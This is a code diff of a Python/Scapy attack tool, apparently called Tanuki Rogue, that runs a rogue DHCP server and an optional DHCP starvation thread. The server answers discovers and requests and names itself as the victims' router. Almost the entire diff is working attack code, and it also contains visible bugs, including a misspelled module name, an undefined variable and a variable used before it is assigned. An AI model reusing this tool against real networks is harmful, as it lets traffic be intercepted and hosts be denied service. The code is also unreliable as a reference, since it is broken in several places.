@@ -8,6 +8,7 @@ import random
 import ipaddress
 import secrets
 import threading
+import time
 
 
 
@@ -39,6 +40,9 @@ def generate_random_ip(net_object, excluded_ips, mac, host_dict):
     return offered_ip
 
 
+
+
+
 def update_starve_targets(acknowledgements, host_list):
     successful_acks = 0
     for mac, xid in acknowledgements: 
@@ -51,7 +55,7 @@ def offer_to_request(packet):
     #build ether and IP to be broadcast and builds appropriate UDP layer
     packet_base = Ether(dst="ff:ff:ff:ff:ff:ff")/IP(src=null_ip, dst="255.255.255.255")/UDP(sport=68, dport=68)
 
-    bootstrap_layer = acket[BOOTP]
+    bootstrap_layer = packet[BOOTP]
     null_ip = "0.0.0.0"
     preserved_bp_fieldnames = ["chaddr", "xid", "htype", "hlen", "flags",]
     preserved_bp_fields = {}
@@ -149,7 +153,7 @@ def dhcp_starve_loop(server, sub, random_discover, random_hosts):
             time.sleep(jitter)
             sendp(random_discover)
 
-        #Pause the main thread for a config set time limit before retrying 
+        #Pause the starve thread for a config set time limit before retrying 
         time.sleep(rogue_config.DHCP_STARVE_TIMEOUT)
         response_sniffer.stop()
         answered_hosts = get_shared_hosts(random_hosts, acknowledgements)
@@ -171,19 +175,17 @@ We check our flags to see if we need to spin up a starvation thread
 Then the rogue server is spun up and begins listeninggg"""
 device_ip = None
 subnet = None
-def start_rogue_dhcp(router_ip=device_ip, server_ip=device_ip, dns_ip=device_ip, interface=conf.iface, lease_time=rogue_config.DAY_LEASE, starve=False):
+def start_rogue_dhcp(router_ip=device_ip, server_ip=device_ip, dns_ip=device_ip, interface=str(conf.iface), lease_time=rogue_config.TEN_MIN_LEASE, starve=False, acc_observed=False):
     device_ip = utilities.get_ip(interface)
     subnet = utilities.get_subnetmask(interface)
+    try:
+        mac_address = config.MAC if config.MAC is not None else get_if_hwaddr(interface)
+    except ValueError:
+        utilities.print_warnin("Interface could not be found, check your network settings and try again!")
+        return "interface_error"
 
     if starve:
         utilities.print_info("Attempting to detect legitimate DHCP server...")
-        mac_address = None
-
-        try:
-            mac_address = config.MAC if config.MAC is not None else get_if_hwaddr(interface)
-        except ValueError:
-            utilities.print_warnin("Interface could not be found, check your network settings and try again!")
-            return "interface_error"
 
         if mac_address is None or mac_address == "00:00:00:00:00:00":
             utilities.print_warning("MAC address could not be determined, try setting it manually in utils/config.py")
@@ -258,13 +260,13 @@ def start_rogue_dhcp(router_ip=device_ip, server_ip=device_ip, dns_ip=device_ip,
     subnet = utilities.get_subnetmask(server_ip)
     
 
-    lease_time = rogue_config.DAY_LEASE
+    lease_time = rogue_config.TEN_MIN_LEASE
     dns_ip = "8.8.8.8"
     net = ipaddress.IPv4Network(f"{server_ip}/{subnet}", strict=False)
     excluded_ips = set()
     host_list = {}
 
-    #Nested prn= function for handling DHCP responses, this is because Scapy only natively allows packet as its arguments
+    #Nested prn= function for handling DHCP responses, this is because Scapy only allows a received packet as its sole argument
     #By defining it here we allow our above variables to be in scope, big headache avoider but wish that scapy would allow user parameters like libpcap
     #or similar libraries 
     def handle_response(packet):
@@ -274,9 +276,10 @@ def start_rogue_dhcp(router_ip=device_ip, server_ip=device_ip, dns_ip=device_ip,
         if starve and packet[BOOTP].chaddr in random_leases_copy: 
             return
         
-        base_layer = Ether(dst="ff:ff:ff:ff:ff:ff")/IP(dst="0.0.0.0")/UDP(sport=67, dport=68)/BOOTP(siaddr=server_ip, htype=2, hlen=6)
+        base_layer = Ether(src=mac_address, dst="ff:ff:ff:ff:ff:ff")/IP(dst="255.255.255.255")/UDP(sport=67, dport=68)/BOOTP(siaddr=server_ip, htype=2, hlen=6)
         dhcp_layer = DHCP(options=[
-                ("message-type", ""),
+                #Leave first option blank, we'll replace that first item as needed
+                ("", ""),
                 ("server_id", server_ip),
                 ("router", server_ip),
                 ("name_server", dns_ip),
@@ -293,34 +296,48 @@ def start_rogue_dhcp(router_ip=device_ip, server_ip=device_ip, dns_ip=device_ip,
                 if option[0] == "message-type": 
                     match option[1]:
                         case 1 | "discover":
+
+                            utilities.print_info(f"DHCP Discover detected from host at {packet_mac}.")
                             dhcp_layer.options[0] = ("message-type", "offer")
                             #Generate a random IP on the subnet and lease it out
-                            base_layer[BOOTP].yiaddr = generate_random_ip(net, excluded_ips, packet[BOOTP].chaddr, host_list)
+                            base_layer[BOOTP].yiaddr = str(generate_random_ip(net, excluded_ips, packet_mac, host_list))
                             
                         case 3 | "request":
-                            dhcp_layer.options[0] = ("message-type", "acknowledgement")
+                            utilities.print_info(f"DHCP Request detected from host at {packet_mac}")
+                            dhcp_layer.options[0] = ("message-type", "ack")
                             #Check if we were the ones who sent the offer, if so, modify the yiaddr with the random IP we generated earlier
-                            if packet_mac in host_list:
-                                base_layer[BOOTP].yiaddr = host_list[packet_mac]
-                            else: 
-                                #If not, attempt to find the requested IP field and switch the yiaddr field to that
-                                for opt in packet[DHCP].options: 
-                                    if isinstance(opt, tuple):
-                                        if opt[0] == "requested_ip":
-                                            base_layer[BOOTP].yiaddr = opt[1]
-                            if base_layer[BOOTP].yiaddr == "0.0.0.0":
-                                if packet.haslayer(IP):
-                                    print(f"Request received but could not determine relevant yiaddr field. Host IP: {packet[IP].src}, skipping acknowledgement..")
-                                return 
+                            requested_ip = None 
+                            utilities.print_info("Attempting to determine requested IP...")
+                            try: 
+                                requested_ip = packet[DHCP].getopt("requested_addr")
+                            except AttributeError:
+                                utilities.print_info("Option 50 [Requested IP] is empty, falling back to bootstrap ciaddr...")
+                            if requested_ip is not None: 
+                                if packet_mac in host_list and requested_ip == host_list[packet_mac]: 
+                                    utilites.print_info("Request matched to previous offer, sending acknowledgement...")
+                                elif packet_mac in host_list and requested_ip != host_list[packet_mac]: 
+                                    utilities.print_warning("Request matched to previous offer, but Option 50 is incongruent with offered IP")
+                                    if not ack_obv: 
+                                        utilities.print_warning("Ignoring observed Option 50 and assigning previously offered IP...")
+                                        utilities.print_warning("You can change this before with --accept-observed")
+                                    else: 
+                                        base_layer[BOOTP].yiaddr = packet[DHCP].getopt("requested_addr")
+                                else: 
+                                    if requested_ip != "0.0.0.0": 
+                                        utilities.print_info("Request detected but host not recognized, sending acknowledgement with observed Option 50 [Requested IP]...")
+                                        base_layer[BOOTP].yiaddr = packet[DHCP].getopt("requested_addr")
+                                        
+
+
                         case _: 
                             return
                     complete_packet = base_layer/dhcp_layer
-                    print(f"Host disovered at {packet[BOOTP].chaddr} and replied to, packet info listed below!")
-                    complete_packet.show()
-                    sendp(complete_packet)
-        
+                    print(complete_packet.show())
+                    sendp(complete_packet, verbose=False)
+                    utilities.print_info(f"Response of type {complete_packet[DHCP].getopt("message-type")} sent!")
+                  
     try: 
-        sniff(opened_socket=sock, prn=handle_response, store=False)
+        sniff(opened_socket=sock, prn=handle_response, store=False, verbose=False)
     except PermissionError:
         utilities.print_error("Tanuki Rogue must be run as root/admin, try using sudo or run the program in an adminstrator shell.")
     except KeyboardInterrupt:
@@ -329,4 +346,5 @@ def start_rogue_dhcp(router_ip=device_ip, server_ip=device_ip, dns_ip=device_ip,
         sock.close()
         if starve:
             starve_thread.join()
-start_rogue_dhcp(interface="enp0s13f0u1")
+utilities.print_info("Starting rogue DHCP server...")
+start_rogue_dhcp()
